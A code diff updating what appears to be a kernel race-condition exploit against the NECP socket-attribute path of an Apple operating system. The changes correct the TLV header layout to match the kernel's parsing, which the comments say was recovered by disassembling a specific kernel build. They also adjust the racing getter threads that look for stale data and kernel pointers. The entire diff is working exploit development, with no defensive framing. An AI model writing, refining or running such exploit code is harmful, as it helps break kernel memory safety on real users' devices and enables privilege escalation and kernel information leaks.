@@ -52,7 +52,7 @@
 #import <sys/socket.h>
 #import <unistd.h>
 
-#define P183_BUILD @"p183-necp-sockattr-race-v4-hot"
+#define P183_BUILD @"p183-necp-sockattr-race-v5-tlv5"
 
 /* the train-stable ABI number (see the option-number law above) */
 #ifndef P183_SO_NECP_ATTRIBUTES
@@ -66,15 +66,24 @@
 #define P183_TLV_TRACKER_DOMAIN 12
 #define P183_TLV_DOMAIN_CONTEXT 13
 
-/* TLV header: {type u8, length u16 BE, value[length]} */
+/* TLV header: {type u8, length u32 native LE, value[length]} -- 5 bytes
+   before the value. v5 (2026-12-12, Ghidra on 24C65 kernel core): the RC
+   necp_set_socket_attribute reads the length as a u32 at buffer+offset+1 and
+   sizes the TLV at length+5; necp_buffer_write_tlv writes type at +0, the
+   u32 length at +1 and the value at +5. The v4 header (type u8 + u16 length)
+   never matched a TLV, so every v4 "set rc=0" stored nothing and the get
+   path looked dead on every build. */
+#define P183_TLV_HDR 5
 static int p183_tlv(uint8_t *buf, int cap, uint8_t type,
                     const char *mark, int marklen) {
-    if (cap < 3 + marklen) return -1;
+    if (cap < P183_TLV_HDR + marklen) return -1;
     buf[0] = type;
     buf[1] = (uint8_t)(marklen & 0xff);
-    buf[2] = (uint8_t)(marklen >> 8);
-    memcpy(buf + 3, mark, marklen);
-    return 3 + marklen;
+    buf[2] = (uint8_t)((marklen >> 8) & 0xff);
+    buf[3] = (uint8_t)((marklen >> 16) & 0xff);
+    buf[4] = (uint8_t)((marklen >> 24) & 0xff);
+    memcpy(buf + P183_TLV_HDR, mark, marklen);
+    return P183_TLV_HDR + marklen;
 }
 
 static int p183_is_kptr(uint64_t v) {
@@ -139,13 +148,14 @@ static void *p183_getter_thread(void *arg) {
                tenant) */
             if (len >= 4) {
                 uint8_t t = buf[0];
-                uint16_t vl = (uint16_t)(buf[1] | (buf[2] << 8));
+                uint32_t vl = (uint32_t)buf[1] | ((uint32_t)buf[2] << 8) |
+                              ((uint32_t)buf[3] << 16) | ((uint32_t)buf[4] << 24);
                 if (t == P183_TLV_DOMAIN &&
                     (int)vl != g_p183_markAlen && (int)vl != g_p183_markBlen)
                     stale = 1;
-                if (!stale && len >= (size_t)(3 + vl) && vl > 4) {
-                    if (memcmp(buf + 3, g_p183_markA, 5) != 0 &&
-                        memcmp(buf + 3, g_p183_markB, 5) != 0)
+                if (!stale && vl <= len && len >= (size_t)(P183_TLV_HDR + vl) && vl > 4) {
+                    if (memcmp(buf + P183_TLV_HDR, g_p183_markA, 5) != 0 &&
+                        memcmp(buf + P183_TLV_HDR, g_p183_markB, 5) != 0)
                         stale = 1;
                 }
             }
@@ -308,8 +318,8 @@ static void *p183_getter_thread(void *arg) {
                                    "P183A%032dA", 1) + 1;
         g_p183_markBlen = snprintf(g_p183_markB, sizeof g_p183_markB,
                                    "P183B%01024dB", 2) + 1;
-        g_p183_expA = 3 + g_p183_markAlen;
-        g_p183_expB = 3 + g_p183_markBlen;
+        g_p183_expA = P183_TLV_HDR + g_p183_markAlen;
+        g_p183_expB = P183_TLV_HDR + g_p183_markBlen;
 
         pthread_t churnT, getT1, getT2;
         pthread_create(&churnT, NULL, p183_churn_thread, NULL);
